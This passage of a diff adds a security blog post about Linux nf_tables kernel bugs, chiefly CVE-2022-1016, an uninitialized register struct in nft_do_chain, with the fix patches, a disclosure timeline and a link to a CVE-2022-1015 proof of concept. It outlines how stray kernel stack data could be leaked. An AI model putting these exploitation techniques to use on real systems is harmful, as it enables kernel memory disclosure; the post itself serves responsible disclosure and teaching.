+-		return reg * NFT_REG_SIZE / NFT_REG32_SIZE;
++		*preg = reg * NFT_REG_SIZE / NFT_REG32_SIZE;
++		break;
++	case NFT_REG32_00...NFT_REG32_15:
++		*preg = reg + NFT_REG_SIZE / NFT_REG32_SIZE - NFT_REG32_00;
++		break;
+ 	default:
+-		return reg + NFT_REG_SIZE / NFT_REG32_SIZE - NFT_REG32_00;
++		return -ERANGE;
+ 	}
++
++	return 0;
+ }
+```
+
+------------------------------------------------------------------------
+
+## 5. CVE-2022-1016
+
+I found `CVE-2022-1016` whilst getting familiar with `nf_tables` in order to devise an exploitation strategy. Honestly, it’s pretty boring, so I won’t spend too long on it.
+
+Remember that `nft_do_chain` routine? And the `struct nft_regs` that was used by the expressions? If you’ve been paying attention, you could’ve probably spotted the vulnerability in subsection 3.2.
+
+Turns out that the registers are not zeroed out before they are used!
+
+``` c
+unsigned int
+nft_do_chain(struct nft_pktinfo *pkt, void *priv)
+{
+    const struct nft_chain *chain = priv, *basechain = chain;
+    const struct net *net = nft_net(pkt);
+    struct nft_rule *const *rules;
+    const struct nft_rule *rule;
+    const struct nft_expr *expr, *last;
+    struct nft_regs regs; // <------------------ NEVER INITIALIZED
+    unsigned int stackptr = 0;
+    struct nft_jumpstack jumpstack[NFT_JUMP_STACK_SIZE];
+    bool genbit = READ_ONCE(net->nft.gencursor);
+    struct nft_traceinfo info;
+
+    info.trace = false;
+    if (static_branch_unlikely(&nft_trace_enabled))
+	    nft_trace_init(&info, pkt, &regs.verdict, basechain);
+do_chain:
+    if (genbit)
+	    rules = rcu_dereference(chain->rules_gen_1);
+    else
+	    rules = rcu_dereference(chain->rules_gen_0);
+
+next_rule:
+    rule = *rules;
+    regs.verdict.code = NFT_CONTINUE;
+    for (; *rules ; rules++) {
+    // Start executing expressions, you know the drill..
+        ...
+     
+    }
+    ...       
+}
+```
+
+Yeah…. that’s literally it. It was hard *not* to notice when debugging the OOB read and write bugs from CVE-2022-1015.
+
+Exploitation would be quite straightforward. You can reuse the same techniques that I discussed before to leak data from the registers, either using side-channels (this would work universally), using dynamic sets (introduced in v4.1), or `nft_payload` packet writes (introduced in v4.5).
+
+Due to there being so many call stacks through which `nft_do_chain` can be called, CVE-2022-1016 could potentially leak about 512 bytes of stray stack data (if not more). You’d have to put in some work to properly identify every call stack. Left as an excercise to the reader?!
+
+------------------------------------------------------------------------
+
+### 5.1. Affected versions and patch
+
+Kernels starting from version 3.13-rc1 ([commit 96518518cc41](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=96518518cc417bb0a8c80b9fb736202e28acdf96)) are vulnerable. This is the original merge of `nf_tables`. I have no idea how this survived for eight and a half years, because to me it stuck out like a sore thumb.
+
+Anyway, this was fixed in v5.17 as well ([commit 4c905f6740a3](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=4c905f6740a365464e91467aa50916555b28213d)).
+
+The patch:
+
+``` diff
+diff --git a/net/netfilter/nf_tables_core.c b/net/netfilter/nf_tables_core.c
+index 36e73f9828c50..8af98239655db 100644
+--- a/net/netfilter/nf_tables_core.c
++++ b/net/netfilter/nf_tables_core.c
+@@ -201,7 +201,7 @@ nft_do_chain(struct nft_pktinfo *pkt, void *priv)
+ 	const struct nft_rule_dp *rule, *last_rule;
+ 	const struct net *net = nft_net(pkt);
+ 	const struct nft_expr *expr, *last;
+-	struct nft_regs regs;
++	struct nft_regs regs = {};
+ 	unsigned int stackptr = 0;
+ 	struct nft_jumpstack jumpstack[NFT_JUMP_STACK_SIZE];
+ 	bool genbit = READ_ONCE(net->nft.gencursor);
+```
+
+Not much to say here.
+
+------------------------------------------------------------------------
+
+## 6. Closing thoughts
+
+I went in with low expectations, and ultimately found some pretty funny bugs, so overall I’m quite happy with my results🙂. I feel like I’ve also learned a lot about the Linux networking stack, and of course about `nf_tables` and netfilter specifically. This was also the first time I had to write a kernel exploit in a softirq.
+
+I rewrote the exploit for a different kernel build than I initially exploited the issue with, and I had to improvise the softirq stuff as to not delay this blog post too much. It works, but I feel like there might be a nicer solution, so if you have any ideas or remarks, do tell.
+
+------------------------------------------------------------------------
+
+### 6.1. CVE-2022-1015 exploit code
+
+You can find a PoC [on my github](https://github.com/pqlx/CVE-2022-1015). As usual, I’m not legally liable for anything you do with it.
+
+------------------------------------------------------------------------
+
+## 7. Timeline
+
+| Event | Time |
+|----|----|
+| Initial report to security@kernel.org sent | Thu, 17 Mar 2022 03:08:11 +0100 |
+| Maintainer publishes preliminary patches in report thread | Thu, 17 Mar 2022 04:40:47 +0100 |
+| Affected versions determined | Fri, 18 Mar 2022 00:28:46 +0100 |
+| Patches merged into Linus’ branch | Fri, 25 Mar 2022 11:50:29 +0100 |
+| Public disclosure to oss-security@lists.openwall.com | Mon, 28 Mar 2022 20:28:21 +0200 |
+
+I’d like to thank the people over at security@kernel.org and linux-distros@vs.openwall.com for their extremely fast triage and resolution of the problem!
+
+------------------------------------------------------------------------
+
+That’s all, hope you enjoyed! If you have any further questions, or you found a mistake, feel free to shoot me a message :p
+
+## Related Posts
